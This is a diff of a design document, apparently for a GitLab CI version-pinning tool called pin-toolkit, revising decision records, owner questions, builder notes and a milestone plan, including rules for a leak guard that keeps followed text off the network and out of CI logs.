+| VD61 | (rev. 4, *owner* round 5 deferred Q7; designer's call on form) Consumers of this project's definitions are not searched (§17). When definitions in files reached only from orphan roots were pinned or updated, the end-of-run summary ends with `pin-toolkit: summary: note: <n> variables pinned in files no pipeline here includes; other projects that include them are not checked: <f:l>, …` (rev. 5, r4 L5: `1 variable` for one), also when it is the block's only content; not in JSON; (rev. 5) like the whole block, not printed with the summary off or at `quiet` (P §10.6) | the user learns where the tool's view ends; JSON stays independent of the summary switch (P PA4) |
+| VD62 | (rev. 4, review L3; designer's extension) **Report output.** Followed text appears in rows, reasons, JSON and the `policy` debug line only for groups that were looked up (trusted destination or `send-followed-text`). Otherwise a composed reference holding followed text is printed as written at the use site (rows, rule-1/rule-4 conflict reasons), and the leak-guard reason prints `<host>` only when the host is not followed text, else `a host named in <label>`. (rev. 5, r4 L9) The same holds for a `parse_use` error of such a group, a YAML error of a followed file and an occurrence description: they name label, line and key path, never a followed value | the guard keeps followed text (possibly a secret) off the network; it must keep it out of CI logs too |
 | VD63 | (rev. 4, review L8; designer's call on the type) **One parse per group.** `Plugin::Parsed` (associated type); `parse_use(&self, u, text) -> Result<Self::Parsed, Skip>`, `location(&self, &Parsed) -> Option<Location>`, `resolve_use(&self, ctx, u, &Parsed) -> Plan` (§5.3). Property: every request a group's lookup sends goes to the host of its `location()` | the guard decided on one parse and the lookup used another; one value makes them the same by construction |
 
-When merged into the spec, VD1–VD63 become D74 onward (rev. 4: G1 takes D73), and the owner's calls in this document
-are recorded with "By: owner".
+When merged into the spec, VD1–VD63 get D-numbers after D73 (G1) in merge order (rev. 5, r4 L7:
+P's PDs merge first, because M-D…M-G land before V1, so the VD block starts after them; rev. 4
+said D74 onward), and the owner's calls in this document are recorded with "By: owner".
 
 ---
 
@@ -1643,9 +1729,10 @@ All six questions of revision 1 are closed (*owner*, round 2):
 - Q5. Custom CI config path. **Closed:** no `pipeline-roots` key; roots defined without
   circularity (VD4).
 - Q6. Order with G1. **Closed:** G1 first, as its own milestone, literal hosts only; V1 adds
-  the computed host; V1's baseline is the G1 merge commit (§15; rev. 3: the commit V1a starts
-  from; rev. 4: the G1 merge commit again, §15.1, and V1c replaces G1's `skipped (templated
-  host)`, §6.6).
+  the computed host; V1's baseline is the commit V1a starts from, which contains G1 and the
+  M-P/M-O/M-C snapshot changes (§15.1; rev. 5, r4 M2; rev. 4 said the G1 merge commit, which
+  the M-milestones' intended snapshot changes contradict); V1c replaces G1's `skipped
+  (templated host)`, §6.6.
 
 Round 3 and 4 (*owner*) closed the rev. 2 watch list: VD34 is replaced (use-site pins stay,
 owner Q3), VD40 is replaced (read at the ref with `gix`, owner Q2), VD41 stays.
@@ -1662,8 +1749,24 @@ Closed in revision 4 (*owner* round 5 accepted every recommendation of `open-que
 - Q11. `send-followed-text`: **name kept**; the reason text names host, label and both
   remedies (VD47, row 61, S28).
 
-Open after revision 4: none. Revision 4's designer's calls (VD58–VD63 and the forms marked
-"designer's call" in P PD44–PD47) are listed in the change log for the owner to check.
+Open after revision 5 (for the owner; nothing here blocks the build):
+
+- **O-1** (r4 L4, the review's optional owner question). Should `check-upstream` ("ask GitLab
+  first for branch includes", VD58) also be settable in the personal global config? Today
+  it can be set per repository, per trusted group folder, with `PIN_TOOLKIT_CHECK_UPSTREAM`
+  or with `--check-upstream`, but not in the global file (P §9.8, §11.6), although it is a
+  personal network preference. *Recommendation*: yes. Add `[plugins.gitlab-ci]
+  check-upstream` to the global file's schema next to `[plugins.gitlab-ci.sources]` (rev. 3
+  added only that table to `GlobalFile`); it is the lowest file layer, so a group or
+  repository value still overrides it, and env and CLI override all. It widens no leak:
+  the requests go to the same file hosts as the API fallback, under the same credential
+  rules, and in CI the global file is read only when named (P PD44). Cost: one key in the
+  global schema, one row in P §11.6, one `config show` origin. Until the owner answers,
+  the design stays as written (not global).
+
+Revision 4's designer's calls (VD58–VD63 and the forms marked "designer's call" in P
+PD44–PD47) are listed in the change log for the owner to check; revision 5's are marked
+*designer* in its change log (R5-4's "no API step for X", R5-5, R5-7).
 
 ---
 
@@ -1686,14 +1789,26 @@ Open after revision 4: none. Revision 4's designer's calls (VD58–VD63 and the 
 - (rev. 4, review L7) No `reason` → `reason_class` table: every skip is created as
   `Skip { class, text }` (§5.2, VD56); the builder picks the class at each creation site from
   P §10.6's closed set and examples.
+- (rev. 5, r4 L3, second part) Whether a `check-upstream` 404 for the **file** (the project
+  exists upstream, the file does not at that branch) should still fall back to the local
+  copy. The design falls back on every failure (VD58). The builder may tell the two 404s
+  apart only if the Files API does so reliably (the response body names `File` or
+  `Project`); then a file-404 may skip the fallback and make the include unreadable (the
+  safe side, VD5), with a test for each case. Otherwise keep the fallback.
+- (rev. 5, r4 M1) How `ProjectEnv.sources` keeps, per project, both the nearest entry and the
+  nearest non-repository entry (§5.3), provided a repository-layer URL never serves a want
+  with `in_followed_file`.
 
 ### 15.1 Milestone order (rev. 3, review M6; rev. 4; authoritative for both designs)
 
 One order for this design and the policy design; each milestone is green on its own and
 names the scenarios that accept it (S = this design §2, PT- = P §13.2). G1 first (*owner*,
-Q6). V1's zero-drift **baseline** is the G1 merge commit (rev. 4; rev. 3: the commit V1a starts
-from, `fda6286` before that): VG4 and S14 compare against the output of that commit, which
-already reports a `$`-host component as `skipped (templated host)`. Rev. 4 splits V1e into
+Q6). V1's zero-drift **baseline** is the commit V1a starts from (rev. 5, r4 M2; rev. 4 said
+the G1 merge commit, rev. 3 the commit V1a starts from, `fda6286` before that). That commit
+contains G1 and the intended snapshot changes of M-P, M-C and M-O (JSON `projects`,
+`warnings`, `reason_class`, the stderr summary, the old keys removed), and M-G's when it
+stays before V1a; VG4 and S14 compare against its output, which already reports a `$`-host
+component as `skipped (templated host)`. Rev. 4 splits V1e into
 V1e-1 (following over the API, with every output bound) and V1e-2 (local sources), and plans
 V2a after V1g.
 
@@ -1705,14 +1820,14 @@ V2a after V1g.
 | 4 | M-C | P §8 without §8.7: `[pin]`, rules, closest layer first, `whose`, `trusted-registries` (global/env/cli layers), derived own registry path (needs `pin_core::git::origin`, VD24, which moves here from V1e), `trust-gitlab-registry`, `--pin`, old keys removed, styles `digest`/`off`. Rev. 4: projects API only on the primary or a global `[hosts]` host (H1, PD36), `pin.own` (PD45), `pin_core::registry_host::canonical_host` and the extended `PUBLIC_REGISTRIES` (PD47), `Ctx::own_registry_path` | M-P | PT-C1–PT-C7, PT-C10–PT-C20 |
 | 5 | M-O | P §10: verbosity, diagnostics, JSON `warnings` (with `class`), `reason_class` (from `Skip`, VD56), end-of-run summary including its note line (VD61; fed from V1d) | M-C | PT-V1–PT-V12 |
 | 6 | M-G | P §6 group config: `trusted-groups`, CI rule, `group-config-in-ci`, list replacement, owner check; trust keys from the group layer (P §11.6). Rev. 4: global config in CI only when named (PD44, `--global-config`), a loose project's root file in a trusted folder as group layer (PD46), `pin.own` from the group layer. V1a–V1e-1 do not need it; it may move to just before V1e-2 | M-O | PT-G1–PT-G16 |
-| 7 | V1a | `yaml::tree`, `origin` types (with `Skip`, VD56), `run_project` per project then plugin, zero drift against the G1 merge commit | M-O (rev. 4, review nit: M-G may move later) | S14, S15, VG4 property |
+| 7 | V1a | `yaml::tree`, `origin` types (with `Skip`, VD56), `run_project` per project then plugin, zero drift against the commit V1a starts from (rev. 5, r4 M2) | M-O (rev. 4, review nit: M-G may move later) | S14, S15, VG4 property |
 | 8 | V1b | pipeline files, roots, local includes, merge, structure (§6.1 local part, §6.2) | V1a | §6.8 rows 1–12, 20, 26–29, 40–42, 46, 47 (pipeline unit) |
 | 9 | V1c | scopes, expansion, predefined values (no env), `$CI_REGISTRY_IMAGE` through `Ctx::own_registry_path` (VD60), include entries with the computed component host, which replaces G1's `skipped (templated host)` in both forms | V1b | S6, S8, S9, S13, S26, S50; rows 13–15, 21–25, 30–39, 48, 67 |
 | 10 | V1d | grouping, classes, per-group decisions (VD35), sharing (VD36–VD38), routing, one parse per group (VD63), post-check, rows, `variable`/`uses` keys, orphan-root note (VD61) | V1c | S1–S5, S7, S10–S12, S16–S20, S25, S35, S51; rows 16–19, 35b, 44, 45, 49–57, 65, 66, 72 |
-| 11 | V1e-1 | follow over the GitLab API: `externals`, Files API (`file_raw`), `sources` URL entries, file host (VD59), budget, warnings, VD55 (rev. 4), leak guard (VD47), `send-followed-text` with its warnings (L5), report rule (VD62) | V1d, M-C, M-O | S22–S24, S28–S30, S34, S39, S40, S43, S44, S46, S47, S52; rows 43–43c, 45b, 61–64, 68, 70, 71; the H1 planted violations (rev. 3 and S46) |
-| 12 | V1e-2 | local sources: `sources` paths (VD48), run repositories, `group_dirs`, `git::read_at` with `gix` (VD40, VD50), ownership (VD49), check-upstream (VD58); `cargo deny check`; `nix build .#pin-toolkit-static` | V1e-1, M-G | S21, S27, S31–S33, S41, S42, S48, S49; the H2 planted violations |
-| 13 | V1f | downstream `trigger: project` (VD52, with L1's `branch` rule) | V1e-2 | S36–S38, S45; rows 58–60, 69 |
-| 14 | V1g | owner-example fixtures, oracle (opt-in), README variables section, spec amendments (§16) | V1f | full S1–S52 suite; one recorded oracle run |
+| 11 | V1e-1 | follow over the GitLab API: `externals`, Files API (`file_raw`), `sources` URL entries (rev. 5: repository-layer URLs only for wants without `in_followed_file`), file host (VD59), budget, warnings, VD55 (rev. 4), leak guard (VD47), `send-followed-text` with its warnings (L5), report rule (VD62, rev. 5 with L9). (rev. 5, r4 L8) No local path is read: a repository-layer local path is already S27's config error; a global or group local path is ignored with a `verbose` note until V1e-2 | V1d, M-C, M-O | S22–S24, S27, S28 (with its rev. 5 variant), S29, S30, S34, S39, S40, S43, S44, S46, S47 (with variant (a)), S52; rows 43–43c, 45b, 61–64, 68, 70, 71, 73; the H1 planted violations (rev. 3 and S46) and rev. 5's M1 a and L9 |
+| 12 | V1e-2 | local sources: `sources` paths (VD48; rev. 5: file host = the checkout's origin host), run repositories, `group_dirs`, `git::read_at` with `gix` (VD40, VD50), ownership (VD49), check-upstream (VD58, rev. 5 with L3's note); `cargo deny check`; `nix build .#pin-toolkit-static` | V1e-1, M-G | S21, S31–S33, S41, S42, S48, S49, S53; row 74; the H2 planted violations and rev. 5's M1 b |
+| 13 | V1f | downstream `trigger: project` (VD52, with L1's `branch` rule; rev. 5: X's own computed values, §6.3) | V1e-2 | S36–S38, S45, S54; rows 58–60, 69, 75; rev. 5's M3 planted violation |
+| 14 | V1g | owner-example fixtures, oracle (opt-in), README variables section, spec amendments (§16) | V1f | full S1–S54 suite; one recorded oracle run |
 | 15 | M-H | P §12: `--help` notice, `pin-toolkit man` (clap_mangen), man page in the Nix package and dist, README "Leak guard" and trust sections | V1e-1 | PT-H1–PT-H4 |
 | 16 | M-V (optional, last) | P §8.7 `style = version`, exactness only | M-C | PT-C8, PT-C9 |
 | 17 | V2a (planned, after V1) | child pipelines (`trigger: include:`) through VD52's forwarded scope (VD19 rev. 4, *owner* round 5); a short design addendum (scenarios, planted violations) precedes the build | V1g | its addendum's scenarios |
@@ -1732,9 +1847,9 @@ V2a after V1g.
 | §6.4 | optional row keys `variable`, `uses` (with `external`), `reason_class`; human suffix |
 | §6.9 | `yaml::tree` (collection anchors, merge keys, `!reference` args) |
 | §7.1 | `[plugins.gitlab-ci] follow` (group and repository layers; env `PIN_TOOLKIT_FOLLOW`, flag `--no-follow`, PD24), `[plugins.gitlab-ci.sources]` (global, group and repository layers; local paths not in a repository config, VD48); `PIN_TOOLKIT_VARIABLES`, `--no-variables` as shorthands for P's `variable`/`variable-part` categories; `send-followed-text` and the other trust keys of P §11; defaults from P §7; (rev. 4) `[plugins.gitlab-ci] check-upstream` (group and repository layers; env `PIN_TOOLKIT_CHECK_UPSTREAM`, flag `--check-upstream`, VD58), `--global-config`/`PIN_TOOLKIT_GLOBAL_CONFIG` (P PD44) |
-| §7.3 (security) | the leak guard (VD47); local sources only from trusted configuration and only real checkouts of the project (VD48, VD49); (rev. 4) the resolve set is repository-widenable and no trust signal; file host (VD59); report rule (VD62) |
+| §7.3 (security) | the leak guard (VD47); local sources only from trusted configuration and only real checkouts of the project (VD48, VD49); (rev. 4) the resolve set is repository-widenable and no trust signal; file host (VD59; rev. 5: repository-layer `sources` URLs only for the repository's own addresses, a local copy's origin host); report rule (VD62) |
 | §10 | the milestone order of §15.1 |
-| §12 | D74+ from §13 (VD1–VD63; rev. 4: G1 takes D73) |
+| §12 | D-numbers for VD1–VD63 from §13, after D73 (G1) and after P's PDs, in merge order (rev. 5, r4 L7) |
 | README | variables section: what is resolved, the skip reasons, the classes and how to switch them, followed includes, downstream pipelines and their sources, **the reader rule verbatim** (§5.6), the warnings, the settings-variable caveat, the env-only-reader caveat with the hint to switch `variable-part` off, the schema rule (additive keys keep v1), a self-managed host must be configured locally, the `CI_JOB_TOKEN` allowlist for followed private projects (M9), downstream projects with a custom CI path are not read; (rev. 4) `$CI_REGISTRY_IMAGE` (VD60), `check-upstream` (VD58), the orphan-root note (VD61); the leak guard and trust sections are P §12's |
 
 ---
